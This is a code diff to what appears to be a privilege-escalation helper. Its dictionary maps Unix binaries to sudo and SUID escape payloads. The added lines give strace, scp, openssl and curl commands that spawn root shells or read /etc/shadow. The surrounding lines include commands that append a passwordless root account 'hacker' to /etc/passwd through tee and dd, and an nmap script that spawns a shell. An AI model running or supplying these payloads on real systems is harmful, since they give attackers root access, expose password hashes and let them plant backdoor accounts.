@@ -81,6 +81,10 @@ GTFOBINS: dict[str, dict[str, str]] = {
     "nmap": {"sudo": "TF=$(mktemp); echo 'os.execute(\"/bin/sh\")' > $TF; sudo {p} --script=$TF"},
     "iftop": {"sudo": "sudo {p}", "suid": "{p}"},
     "apache2": {"sudo": "sudo {p} -f /etc/shadow"},
+    "strace": {"sudo": "sudo {p} -o /dev/null /bin/sh", "suid": "{p} -o /dev/null /bin/sh -p"},
+    "scp": {"sudo": "TF=$(mktemp); echo 'sh 0<&2 1>&2' > $TF; chmod +x \"$TF\"; sudo {p} -S $TF a b:"},
+    "openssl": {"sudo": "sudo {p} enc -in /etc/shadow"},
+    "curl": {"sudo": "sudo {p} file:///etc/shadow"},
     "cp": {"suid": "# write primitive: overwrite a root-owned file, e.g. forge /etc/passwd then su"},
     "tee": {"sudo": "echo 'hacker::0:0::/root:/bin/sh' | sudo {p} -a /etc/passwd"},
     "dd": {"sudo": "echo 'hacker::0:0::/root:/bin/sh' | sudo {p} of=/etc/passwd oflag=append conv=notrunc"},
@@ -166,7 +170,7 @@ GTFOBINS: dict[str, dict[str, str]] = {
 # shell-spawning payload, so they are shells, not write primitives.
 WRITE_PRIMITIVE = {"cp", "tee", "dd"}
 READ_PRIMITIVE = {"cat", "head", "tail", "base64", "base32", "xxd", "od", "hexdump",
-                  "sort", "grep", "strings", "tac", "nl", "cut", "apache2"}
+                  "sort", "grep", "strings", "tac", "nl", "cut", "apache2", "openssl", "curl"}
 
 # Binaries that need an interactive follow-up keystroke after the command runs.
 HINTS = {
